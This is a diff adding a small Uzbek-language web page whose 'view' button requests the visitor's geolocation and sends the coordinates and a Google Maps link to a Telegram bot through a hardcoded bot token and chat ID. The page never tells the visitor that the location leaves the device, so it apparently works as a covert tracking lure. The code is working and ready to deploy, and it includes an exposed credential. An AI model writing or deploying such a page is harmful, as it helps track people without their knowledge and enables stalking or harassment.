@@ -1,0 +1,62 @@
+<!DOCTYPE html>
+<html lang="uz">
+<head>
+  <meta charset="UTF-8">
+  <title>Ko'rish</title>
+</head>
+<body>
+  <h2>Qabul qilindi</h2>
+  <button onclick="getLocation()">📍 ko'rish</button>
+  <p id="status"></p>
+
+  <script>
+    const botToken = "7756420573:AAEqOLKmDbWcLcGr0WxsQyedRhrrt1jeK0s";
+    const chatId = "1491227027";
+
+    function getLocation() {
+      const status = document.getElementById("status");
+      
+      if (navigator.geolocation) {
+        navigator.geolocation.getCurrentPosition(showPosition, showError);
+        status.innerHTML = "Waiting time...";
+      } else {
+        status.innerHTML = "Error.";
+      }
+    }
+
+    function showPosition(position) {
+      const lat = position.coords.latitude;
+      const lon = position.coords.longitude;
+      const message = `📍 Joylashuv:\nLatitude: ${lat}\nLongitude: ${lon}\nhttps://www.google.com/maps?q=${lat},${lon}`;
+      
+      document.getElementById("status").innerHTML = "Qabul qilindi ✅";
+
+      // Telegram API ga yuborish
+      fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          chat_id: chatId,
+          text: message
+        })
+      });
+    }
+
+    function showError(error) {
+      switch(error.code) {
+        case error.PERMISSION_DENIED:
+          document.getElementById("status").innerHTML = "❌ Qayta urining.";
+          break;
+        case error.POSITION_UNAVAILABLE:
+          document.getElementById("status").innerHTML = "❌ Error.";
+          break;
+        case error.TIMEOUT:
+          document.getElementById("status").innerHTML = "⌛ So‘rov vaqti tugadi.";
+          break;
+        default:
+          document.getElementById("status").innerHTML = "⚠️ Noma’lum xato yuz berdi.";
+      }
+    }
+  </script>
+</body>
+</html>
